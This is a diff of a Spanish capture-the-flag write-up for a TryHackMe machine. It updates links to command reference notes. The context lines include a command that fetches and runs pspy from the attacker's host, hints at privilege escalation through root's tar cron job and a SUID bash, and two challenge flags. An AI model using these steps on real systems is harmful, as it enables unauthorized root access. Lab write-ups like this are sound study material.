@@ -145,7 +145,7 @@ THM{96dc7bd50d2fb98fcece01560788b5ab}
 
 ## 6. Enumeración: el cron de root que usa `tar`
 
-`sudo -l` no da nada (`Sorry, user webdev may not run sudo on coldstart`). Subimos **pspy** para ver qué ejecuta root en segundo plano (ver `Comando Rapido/Escalada de privilegios Linux.md`):
+`sudo -l` no da nada (`Sorry, user webdev may not run sudo on coldstart`). Subimos **pspy** para ver qué ejecuta root en segundo plano (ver `Comando Rapido/Pspy.md`):
 
 ```bash
 wget http://IP_LOCAL/pspy64 && chmod +x pspy64 && ./pspy64
@@ -239,4 +239,4 @@ THM{e6ee84a483d67ade06936fcfd1433e8a}
 5. **`touch --`** con `--` **separado** para crear ficheros que empiezan por guiones.
 6. **`euid` vs `uid`**: un binario SUID solo levanta el euid; por eso se comprueba con `id` y se usa `bash -p`.
 
-> Comandos relacionados: `Comando Rapido/Enumeracion web.md`, `Comando Rapido/Escalada de privilegios Linux.md`, `Comando Rapido/Shells y transferencia.md`, `Comando Rapido/Comandos básicos.md` (FTP/SCP).
+> Comandos relacionados: `Comando Rapido/Gobuster.md`, `Comando Rapido/Pspy.md`, `Comando Rapido/Reverse shells.md`, `Comando Rapido/FTP.md` y `Comando Rapido/SSH.md` (SCP).
